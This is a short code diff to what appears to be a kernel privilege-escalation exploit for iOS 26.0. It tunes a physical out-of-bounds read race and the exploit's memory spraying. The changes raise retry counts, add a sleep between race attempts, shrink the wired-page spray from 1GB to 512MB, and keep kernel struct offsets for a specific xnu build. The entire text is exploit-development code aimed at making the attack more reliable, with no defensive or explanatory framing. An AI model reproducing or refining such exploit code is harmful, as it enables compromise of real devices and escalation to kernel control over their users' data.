@@ -79,12 +79,13 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 3
 #define MAX_MLOCK                      4096
 
-#define PE_V2_MAX_RETRIES              8
+#define PE_V2_MAX_RETRIES              15
 #define PE_V2_RETRY_SETTLE_SECONDS     2
 #define PE_V2_BOUNDED_SEARCH           1
 
-#define PE_V2_RACE_INNER_CAP           200
-#define PE_V2_RACE_INNER_BONUS         50
+#define PE_V2_RACE_INNER_CAP           80
+#define PE_V2_RACE_INNER_BONUS         30
+#define PE_V2_RACE_USLEEP              50
 
 // ===== Kernel struct field offsets — iOS 26.0 (xnu-12377) =====
 // Source: W0lfSword XPF-verified values (2026-08-31)
@@ -747,6 +748,7 @@ static kern_return_t physical_oob_read_mo(mach_port_t memoryObject,
             }
         }
         if (tryIdx == PE_V2_RACE_INNER_CAP) break;
+        usleep(PE_V2_RACE_USLEEP);
     }
     targetObject = 0;
     if (!readRaceSucceeded) return 1;
@@ -1149,10 +1151,10 @@ static bool pe_v2(void) {
     initialize_physical_read_write(OOB_PAGES_NUM * PAGE_SIZE);
 
     mach_vm_size_t wiredEntrySize = PAGE_SIZE;
-    mach_vm_size_t wiredTotalSize = 1024ULL * 1024ULL * 1024ULL; // 1GB
+    mach_vm_size_t wiredTotalSize = 512ULL * 1024ULL * 1024ULL; // 512MB
     uint64_t nWiredEntries = wiredTotalSize / wiredEntrySize;
 
-    printf("[i] pe_v2: Allocating %llu wired pages (1GB)...\n", nWiredEntries);
+    printf("[i] pe_v2: Allocating %llu wired pages (512MB)...\n", nWiredEntries);
 
     mach_vm_address_t *wiredAddrs = calloc(nWiredEntries, sizeof(*wiredAddrs));
     if (!wiredAddrs) {
